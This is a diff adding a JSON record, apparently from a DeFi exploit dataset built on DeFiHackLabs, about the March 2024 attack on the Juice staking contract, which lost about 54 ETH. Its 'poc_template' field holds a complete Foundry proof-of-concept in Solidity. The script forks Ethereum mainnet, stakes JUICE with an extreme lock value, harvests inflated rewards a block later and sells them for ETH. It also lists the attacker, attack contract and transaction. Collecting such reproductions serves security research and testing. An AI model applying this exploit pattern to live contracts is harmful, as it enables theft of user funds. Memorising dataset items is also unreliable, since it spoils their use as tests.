@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240301_juice",
+  "slug": "juice_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Juice",
+  "attack_date": "2024-03-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:etherscan.io/address/0x8584ddbd1e28bca4bc6fb96bafe39f850301940e#code",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~54 ETH\n// Attacker : https://etherscan.io/address/0x3fA19214705BC82cE4b898205157472A79D026BE\n// Attack Contract : https://etherscan.io/address/0xa8b45dEE8306b520465f1f8da7E11CD8cFD1bBc4\n// Vulnerable Contract : https://etherscan.io/address/0x8584ddbd1e28bca4bc6fb96bafe39f850301940e\n// Attack Tx : https://etherscan.io/tx/0xc9b2cbc1437bbcd8c328b6d7cdbdae33d7d2a9ef07eca18b4922aac0430991e7\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x8584ddbd1e28bca4bc6fb96bafe39f850301940e#code\n\ninterface IStake {\n    function harvest(\n        uint256\n    ) external;\n    function stake(uint256, uint256) external;\n}\n\ncontract Juice is Test {\n    uint256 blocknumToForkFrom = 19_395_636;\n    IERC20 JUICE = IERC20(0xdE5d2530A877871F6f0fc240b9fCE117246DaDae);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    IStake JuiceStaking = IStake(0x8584DdbD1E28bCA4bc6Fb96baFe39f850301940e);\n\n    Uni_Router_V2 Router = Uni_Router_V2(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D);\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[Start] Attacker ETH balance before exploit\", address(this).balance, 18);\n\n        //stake 0.5 ETH\n        ETHtoJUICE(0.5 ether);\n        JUICE.approve(address(JuiceStaking), type(uint256).max);\n        JuiceStaking.stake(JUICE.balanceOf(address(this)), 3_000_000_000);\n\n        // harvest JUICE token a block later\n        vm.roll(block.number + 1);\n        vm.warp(block.timestamp + 12);\n        JuiceStaking.harvest(0);\n        JUICE.approve(address(Router), type(uint256).max);\n        JUICEtoETH();\n\n        // Log balances after exploit\n        emit log_named_decimal_uint(\"[End] Attacker ETH Balance After exploit\", address(this).balance, 18);\n    }\n\n    function ETHtoJUICE(\n        uint256 amount\n    ) internal {\n        address[] memory path = new address[](2);\n        path[0] = address(WETH);\n        path[1] = address(JUICE);\n        Router.swapExactETHForTokensSupportingFeeOnTransferTokens{value: amount}(\n            0, path, address(this), block.timestamp + 60\n        );\n    }\n\n    function JUICEtoETH() internal {\n        address[] memory path = new address[](2);\n        path[0] = address(JUICE);\n        path[1] = address(WETH);\n        Router.swapExactTokensForETHSupportingFeeOnTransferTokens(\n            JUICE.balanceOf(address(this)), 0, path, address(this), block.timestamp + 60\n        );\n    }\n\n    fallback() external payable {}\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-03/Juice_exp.sol",
+    "is_unlisted": true
+  }
+}
